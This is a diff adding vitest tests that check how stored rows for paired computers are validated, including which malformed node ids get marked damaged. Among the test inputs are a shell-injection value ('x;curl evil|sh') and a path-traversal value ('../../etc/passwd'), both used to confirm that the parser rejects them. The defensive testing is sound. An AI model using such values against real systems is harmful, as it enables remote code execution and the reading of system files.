@@ -6,7 +6,7 @@
  */
 
 import { describe, expect, it } from "vitest";
-import { DAMAGED_SENTENCE, fromRow, type Row } from "./row.js";
+import { DAMAGED_SENTENCE, fromRow, type Row, values } from "./row.js";
 
 // Built from parts so this file holds no private key block for the secret scan to flag.
 const PEM_BEGIN = ["-----BEGIN", "OPENSSH", "PRIVATE", "KEY-----"].join(" ");
@@ -177,4 +177,47 @@ describe("what else a row holds is read the same way", () => {
     }));
     expect(fromRow(row({ setup_json: JSON.stringify(many) })).setup).toHaveLength(40);
   });
+});
+
+describe("a paired computer's row", () => {
+  const NODE = "5f3c9a".repeat(10) + "abcd";
+  const PAIRED: Partial<Row> = {
+    name: "studio",
+    kind: "sidekick",
+    host: null,
+    port: null,
+    user: null,
+    key_ref: null,
+    node_id: NODE,
+  };
+
+  it("is a paired computer with its node id when it passes, and is written back with it", () => {
+    const record = fromRow(row(PAIRED));
+    expect(record).toMatchObject({ kind: "sidekick", name: "studio", nodeId: NODE });
+    expect(values(record).at(-1)).toBe(NODE);
+    expect(values(fromRow(GOOD)).at(-1)).toBeNull();
+  });
+
+  const damagedRows: Array<[string, Partial<Row>]> = [
+    ["a node id that runs a command", { ...PAIRED, node_id: "x;curl evil|sh" }],
+    ["a node id with a space at its end, which an exact match would miss", { ...PAIRED, node_id: `${NODE} ` }],
+    ["a node id that is a path", { ...PAIRED, node_id: "../../etc/passwd" }],
+    ["a node id that is too long", { ...PAIRED, node_id: "a".repeat(129) }],
+    ["no node id", { ...PAIRED, node_id: null }],
+    ["a node id and an address both", { ...PAIRED, host: "studio.example" }],
+    ["a node id and a key both", { ...PAIRED, key_ref: "vault:key-1" }],
+    ["a server row that also names a node", { node_id: NODE }],
+    [
+      "the local row with a node",
+      { name: "local", kind: "local", host: null, port: null, user: null, key_ref: null, node_id: NODE },
+    ],
+    ["a paired computer named local", { ...PAIRED, name: "local" }],
+  ];
+  for (const [what, over] of damagedRows) {
+    it(`is damaged with ${what}`, () => {
+      const record = fromRow(row(over));
+      expect(record.kind).toBe("damaged");
+      expect(JSON.stringify(record)).not.toContain("curl evil");
+    });
+  }
 });
